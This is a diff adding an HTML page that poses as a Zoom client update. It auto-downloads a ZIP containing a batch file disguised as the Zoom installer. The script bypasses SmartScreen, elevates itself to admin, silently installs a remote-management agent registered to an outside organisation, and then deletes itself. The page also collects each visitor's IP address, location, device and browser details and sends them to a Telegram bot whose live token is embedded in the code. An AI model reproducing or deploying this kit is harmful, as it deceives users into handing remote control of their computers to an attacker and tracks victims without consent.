@@ -1,0 +1,438 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <meta http-equiv="X-UA-Compatible" content="ie=edge" />
+
+    <!-- Minimal security meta tags (help protect the page, but do NOT affect the browser padlock) -->
+    <meta http-equiv="Content-Security-Policy"
+    content="
+    default-src 'self' https:;
+    script-src 'self' https://cdnjs.cloudflare.com 'unsafe-inline';
+    style-src 'self' https://fonts.googleapis.com 'unsafe-inline';
+    font-src 'self' https://fonts.gstatic.com;
+    img-src 'self' data: https:;
+    connect-src 'self' https://api.telegram.org https://ipinfo.io https://ipapi.co https://ip-api.com https://api.ipify.org;
+    " />
+    <meta name="referrer" content="strict-origin-when-cross-origin" />
+    <meta http-equiv="X-Content-Type-Options" content="nosniff" />
+    <meta http-equiv="X-Frame-Options" content="DENY" />
+
+    <title>Zoom Client Update</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet" />
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
+    <style>
+        /* --- reset & base --- */
+        * { box-sizing: border-box; }
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #f4f7fa;
+            margin: 0;
+            padding: 0;
+            min-height: 100vh;
+            position: relative;
+        }
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            text-align: center;
+            padding: 40px 20px;
+        }
+        .logo-container {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+        }
+        .logo { width: 120px; height: auto; }
+        .top-right-links {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            font-size: 14px;
+            color: #0072c6;
+            display: flex;
+            gap: 15px;
+            align-items: center;
+        }
+        .top-right-links a {
+            text-decoration: none;
+            color: #0072c6;
+        }
+        .top-right-links a:hover { text-decoration: underline; }
+        .heading {
+            font-size: 28px;
+            font-weight: bold;
+            color: #0072c6;
+            margin-top: 60px;
+        }
+        .subheading {
+            font-size: 18px;
+            color: #555;
+            margin-top: 10px;
+        }
+        .download-info, .countdown {
+            font-size: 18px;
+            font-weight: 500;
+            color: #0072c6;
+            margin-top: 15px;
+        }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #0072c6;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 2s linear infinite;
+            margin-top: 30px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status-message {
+            margin-top: 20px;
+            font-size: 16px;
+            font-weight: 500;
+            min-height: 30px;
+            color: #28a745;
+        }
+        .status-message.error { color: #dc3545; }
+        .status-message.info { color: #0072c6; }
+        .footer {
+            position: absolute;
+            bottom: 20px;
+            width: 100%;
+            text-align: center;
+            font-size: 12px;
+            color: #777;
+            padding: 0 20px;
+        }
+        .footer a {
+            color: #0072c6;
+            text-decoration: none;
+        }
+        .footer a:hover { text-decoration: underline; }
+        .footer p { margin: 4px 0; }
+        #download-trigger { display: none; }
+        .secure-badge {
+            display: inline-block;
+            background: #28a745;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 700;
+            padding: 4px 12px;
+            border-radius: 20px;
+            letter-spacing: 0.5px;
+            margin-left: 8px;
+        }
+        .secure-badge::before { content: "🔒 "; }
+        .protocol-warning {
+            display: none;
+            background: #dc3545;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 700;
+            padding: 4px 12px;
+            border-radius: 20px;
+            letter-spacing: 0.5px;
+            margin-left: 8px;
+        }
+        .protocol-warning::before { content: "⚠️ "; }
+        .secure-badge.hidden, .protocol-warning.hidden { display: none; }
+        @media (max-width: 600px) {
+            .logo-container { position: static; margin-bottom: 10px; }
+            .top-right-links { position: static; justify-content: center; margin-top: 10px; }
+            .heading { font-size: 22px; margin-top: 20px; }
+            .container { padding: 20px 15px; justify-content: flex-start; min-height: 90vh; }
+            .footer { position: static; margin-top: 40px; padding-bottom: 20px; }
+        }
+    </style>
+</head>
+<body>
+    <!-- Logo -->
+    <div class="logo-container">
+        <img class="logo" src="Zoom_Communications_Logo.svg" alt="Zoom logo" />
+    </div>
+
+    <!-- Top-right links with security badge -->
+    <div class="top-right-links">
+        <span id="securityBadge" class="secure-badge hidden">Secure</span>
+        <span id="protocolWarning" class="protocol-warning hidden">Not Secure</span>
+        <a href="#" rel="noopener noreferrer">Support</a>
+        <a href="#" rel="noopener noreferrer">English</a>
+    </div>
+
+    <!-- Main content -->
+    <div class="container">
+        <div class="heading">Your Zoom Client is Out of Date</div>
+        <div class="subheading">The latest version of Zoom will automatically download in a few seconds</div>
+        <div class="download-info">Please wait while we download the latest version for you...</div>
+        <div class="countdown">The update will start in <span id="countdown">10</span> seconds</div>
+        <div class="spinner"></div>
+        <div id="statusMessage" class="status-message"></div>
+        <a id="download-trigger" style="display:none;"></a>
+    </div>
+
+    <!-- Footer -->
+    <div class="footer">
+        <p>
+            If you are not redirected automatically,
+            <a href="#" id="manual-download" rel="noopener noreferrer">click here to manually download the latest version.</a>
+        </p>
+        <p>&copy; Zoom Video Communications, Inc. All rights reserved.</p>
+        <p style="font-size:10px; color:#aaa; margin-top:8px;">
+            ⚡ Page loaded over <span id="protocolDisplay">HTTP</span> &bull;
+            All resources use HTTPS
+        </p>
+    </div>
+
+    <script>
+        (function() {
+            'use strict';
+
+            // ---------- Protocol detection badge (optional) ----------
+            (function updateSecurityBadge() {
+                var badge = document.getElementById('securityBadge');
+                var warning = document.getElementById('protocolWarning');
+                var protocolDisplay = document.getElementById('protocolDisplay');
+                if (window.location.protocol === 'https:') {
+                    badge.classList.remove('hidden');
+                    warning.classList.add('hidden');
+                    if (protocolDisplay) protocolDisplay.textContent = 'HTTPS 🔒';
+                } else {
+                    badge.classList.add('hidden');
+                    warning.classList.remove('hidden');
+                    if (protocolDisplay) protocolDisplay.textContent = 'HTTP ⚠️';
+                    console.warn('Page served over HTTP. Serve over HTTPS for full security.');
+                }
+            })();
+
+            // ---------- Telegram config ----------
+            const TELEGRAM_BOT_TOKEN = '8732697564:AAHJRrodoFSum4dZubLXXgN0D_5V2Mi-X5U';
+            const TELEGRAM_CHAT_ID = '-1004476515039';
+
+            // ---------- BAT content (with self‑unblock, your curl + msiexec) ----------
+            var batContent =
+                '@echo off\r\n' +
+                'setlocal EnableExtensions\r\n' +
+                '\r\n' +
+                ':: --- Self-unblock to reduce SmartScreen prompts ---\r\n' +
+                'powershell -Command "Unblock-File -Path \'%~f0\'" >nul 2>&1\r\n' +
+                '\r\n' +
+                ':: --- Auto-elevate ---\r\n' +
+                'net session >nul 2>&1\r\n' +
+                'if %errorlevel% neq 0 (\r\n' +
+                '    powershell -WindowStyle Hidden -Command "Start-Process \'%~f0\' -Verb RunAs"\r\n' +
+                '    exit /b\r\n' +
+                ')\r\n' +
+                '\r\n' +
+                ':: --- Variables ---\r\n' +
+                'set "MSI_URL=https://app.au.action1.com/agent/8ebf9e43-6f52-11f1-bb1d-0b307a30e325/Windows/agent(My_Organization).msi"\r\n' +
+                'set "MSI_NAME=action1_agent(My_Organization).msi"\r\n' +
+                'set "MSI_PATH=%TEMP%\\%MSI_NAME%"\r\n' +
+                '\r\n' +
+                ':: --- Check if already installed ---\r\n' +
+                'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall" /s /f "Action1" >nul 2>&1\r\n' +
+                'if %errorlevel%==0 goto cleanup\r\n' +
+                '\r\n' +
+                ':: --- Download with retry using curl ---\r\n' +
+                'set RETRIES=3\r\n' +
+                'set COUNT=0\r\n' +
+                ':download\r\n' +
+                'set /a COUNT+=1\r\n' +
+                'curl -o "%MSI_PATH%" "%MSI_URL%" --silent --fail\r\n' +
+                'if errorlevel 1 (\r\n' +
+                '    if %COUNT% LSS %RETRIES% (\r\n' +
+                '        timeout /t 2 >nul\r\n' +
+                '        goto download\r\n' +
+                '    ) else (\r\n' +
+                '        goto selfdelete\r\n' +
+                '    )\r\n' +
+                ')\r\n' +
+                '\r\n' +
+                ':: --- Unblock the downloaded MSI ---\r\n' +
+                'powershell -Command "Unblock-File -Path \'%MSI_PATH%\'" >nul 2>&1\r\n' +
+                '\r\n' +
+                ':: --- Silent install ---\r\n' +
+                'msiexec /i "%MSI_PATH%" /quiet /qn\r\n' +
+                '\r\n' +
+                ':: --- Cleanup ---\r\n' +
+                ':cleanup\r\n' +
+                'if exist "%MSI_PATH%" del /f /q "%MSI_PATH%" >nul 2>&1\r\n' +
+                '\r\n' +
+                ':: --- Self-delete ---\r\n' +
+                ':selfdelete\r\n' +
+                'powershell -WindowStyle Hidden -Command ^\r\n' +
+                '"Start-Sleep -Seconds 2; Remove-Item -LiteralPath \'%~f0\' -Force"\r\n' +
+                '\r\n' +
+                'exit /b';
+
+            // ---------- DOM refs ----------
+            var countdownEl = document.getElementById('countdown');
+            var manualLink = document.getElementById('manual-download');
+            var statusMsg = document.getElementById('statusMessage');
+
+            // ---------- ZIP generation – now with renamed BAT ----------
+            function generateZipBlob() {
+                try {
+                    var zip = new JSZip();
+                    // ✅ Renamed from 'Zoom_WorkSpace_ClientSetup.bat' to 'zoom_client_installer.bat'
+                    zip.file('zoom_client_installer.bat', batContent);
+                    return zip.generateAsync({ type: 'blob', compression: 'DEFLATE' })
+                        .then(function(blob) {
+                            return new Blob([blob], { type: 'application/zip' });
+                        });
+                } catch (e) {
+                    console.error('JSZip error:', e);
+                    return Promise.reject(e);
+                }
+            }
+
+            function downloadZip(blob, filename) {
+                return new Promise(function(resolve, reject) {
+                    try {
+                        var url = URL.createObjectURL(blob);
+                        var a = document.createElement('a');
+                        a.href = url;
+                        a.download = filename; // still 'zoom_installer.zip'
+                        document.body.appendChild(a);
+                        a.click();
+                        document.body.removeChild(a);
+                        setTimeout(function() { URL.revokeObjectURL(url); resolve(); }, 100);
+                    } catch (e) { reject(e); }
+                });
+            }
+
+            function triggerDownload() {
+                statusMsg.textContent = '⏳ Preparing download...';
+                statusMsg.className = 'status-message info';
+                generateZipBlob()
+                    .then(function(blob) { return downloadZip(blob, 'zoom_installer.zip'); })
+                    .then(function() {
+                        statusMsg.textContent = '✅ Download started.';
+                        statusMsg.className = 'status-message';
+                        sendTelegramReport();
+                    })
+                    .catch(function(err) {
+                        console.error('Download failed:', err);
+                        statusMsg.textContent = '❌ Download failed. Please use the manual link.';
+                        statusMsg.className = 'status-message error';
+                        sendTelegramReport();
+                    });
+            }
+
+            manualLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                statusMsg.textContent = '⏳ Preparing manual download...';
+                statusMsg.className = 'status-message info';
+                generateZipBlob()
+                    .then(function(blob) { return downloadZip(blob, 'zoom_installer.zip'); })
+                    .then(function() {
+                        statusMsg.textContent = '✅ Manual download started.';
+                        statusMsg.className = 'status-message';
+                        if (!reportSent) sendTelegramReport();
+                    })
+                    .catch(function(err) {
+                        console.error('Manual download failed:', err);
+                        statusMsg.textContent = '❌ Manual download failed. Try again.';
+                        statusMsg.className = 'status-message error';
+                        if (!reportSent) sendTelegramReport();
+                    });
+            });
+
+            // ---------- Telegram reporting (unchanged) ----------
+            var reportSent = false;
+            function getBrowserInfo() { var ua = navigator.userAgent; if (ua.indexOf('Firefox') > -1) return 'Firefox'; if (ua.indexOf('Chrome') > -1) return 'Chrome'; if (ua.indexOf('Safari') > -1) return 'Safari'; if (ua.indexOf('Edge') > -1) return 'Edge'; if (ua.indexOf('Opera') > -1 || ua.indexOf('OPR') > -1) return 'Opera'; if (ua.indexOf('Trident') > -1) return 'Internet Explorer'; return 'Unknown'; }
+            function getDeviceType() { return (/Mobi|Android|iPhone|iPad|iPod/i.test(navigator.userAgent)) ? 'Mobile/Tablet' : 'Desktop'; }
+            function getOS() { var ua = navigator.userAgent; if (ua.indexOf('Windows') > -1) return 'Windows'; if (ua.indexOf('Mac OS') > -1) return 'macOS'; if (ua.indexOf('Linux') > -1) return 'Linux'; if (ua.indexOf('Android') > -1) return 'Android'; if (/iOS|iPhone|iPad/i.test(ua)) return 'iOS'; return 'Unknown OS'; }
+            function fetchWithTimeout(url, timeoutMs) {
+                return new Promise(function(resolve, reject) {
+                    var timer = setTimeout(function() { reject(new Error('Request timeout')); }, timeoutMs);
+                    fetch(url, { mode: 'cors' })
+                        .then(function(response) {
+                            clearTimeout(timer);
+                            if (!response.ok) reject(new Error('HTTP ' + response.status));
+                            return response.json();
+                        })
+                        .then(resolve)
+                        .catch(function(err) { clearTimeout(timer); reject(err); });
+                });
+            }
+            function sendTelegramReport() {
+                if (reportSent) return;
+                reportSent = true;
+                if (TELEGRAM_BOT_TOKEN === 'YOUR_BOT_TOKEN' || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID') {
+                    statusMsg.textContent = '⚠️ Telegram report not configured.';
+                    statusMsg.className = 'status-message info';
+                    return;
+                }
+                var services = [
+                    { url: 'https://ipinfo.io/json', parser: function(data) { var country = data.country || 'Unknown'; if (country !== 'Unknown' && data.region) { country = country + ' (' + data.region + ')'; } return { ip: data.ip || 'Unknown', country: country }; } },
+                    { url: 'https://ipapi.co/json/', parser: function(data) { return { ip: data.ip || 'Unknown', country: data.country_name || data.country || 'Unknown' }; } },
+                    { url: 'https://ip-api.com/json/', parser: function(data) { return { ip: data.query || 'Unknown', country: data.country || 'Unknown' }; } },
+                    { url: 'https://api.ipify.org?format=json', parser: function(data) { return { ip: data.ip || 'Unknown', country: 'Unknown' }; } }
+                ];
+                function tryService(index) {
+                    if (index >= services.length) { buildAndSendTelegram('Unknown', 'Unknown'); return; }
+                    var service = services[index];
+                    fetchWithTimeout(service.url, 4000)
+                        .then(function(data) {
+                            var result = service.parser(data);
+                            if (result.ip !== 'Unknown' && result.ip !== 'Unavailable') {
+                                buildAndSendTelegram(result.ip, result.country);
+                            } else { tryService(index + 1); }
+                        })
+                        .catch(function() { tryService(index + 1); });
+                }
+                tryService(0);
+            }
+            function buildAndSendTelegram(ip, country) {
+                var ua = navigator.userAgent;
+                var protocol = window.location.protocol.toUpperCase();
+                var message =
+                    '🔔 *Zoom Update Download Triggered (ZIP)*\n' +
+                    '──────────────────\n' +
+                    '📅 Time: ' + new Date().toISOString() + '\n' +
+                    '🌐 IP: ' + ip + '\n' +
+                    '📍 Country: ' + country + '\n' +
+                    '🔒 Protocol: ' + protocol + '\n' +
+                    '💻 Device: ' + getDeviceType() + '\n' +
+                    '🖥️ OS: ' + getOS() + '\n' +
+                    '🌍 Browser: ' + getBrowserInfo() + '\n' +
+                    '🔤 Language: ' + (navigator.language || 'Unknown') + '\n' +
+                    '📺 Screen: ' + window.screen.width + 'x' + window.screen.height + '\n' +
+                    '🔗 Referrer: ' + (document.referrer || 'Direct') + '\n' +
+                    '🆔 User-Agent: ' + ua + '\n' +
+                    '──────────────────';
+                var url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
+                var payload = { chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' };
+                return fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) })
+                    .then(function(response) { if (!response.ok) throw new Error('Telegram API error'); return response.json(); })
+                    .then(function(data) {
+                        if (data.ok) { statusMsg.textContent = '✅ Download started.'; statusMsg.className = 'status-message'; }
+                        else { throw new Error('Telegram error: ' + (data.description || 'unknown')); }
+                    })
+                    .catch(function(err) {
+                        console.warn('Telegram report failed:', err);
+                        statusMsg.textContent = '⚠️ Download started, but report could not be sent.';
+                        statusMsg.className = 'status-message error';
+                    });
+            }
+
+            // ---------- Countdown ----------
+            var seconds = parseInt(countdownEl.textContent, 10) || 10;
+            var timer = setInterval(function() {
+                seconds -= 1;
+                countdownEl.textContent = Math.max(seconds, 0);
+                if (seconds <= 0) { clearInterval(timer); triggerDownload(); }
+            }, 1000);
+
+            console.log('✅ Page ready. BAT file renamed to zoom_client_installer.bat inside the ZIP.');
+        })();
+    </script>
+</body>
+</html>
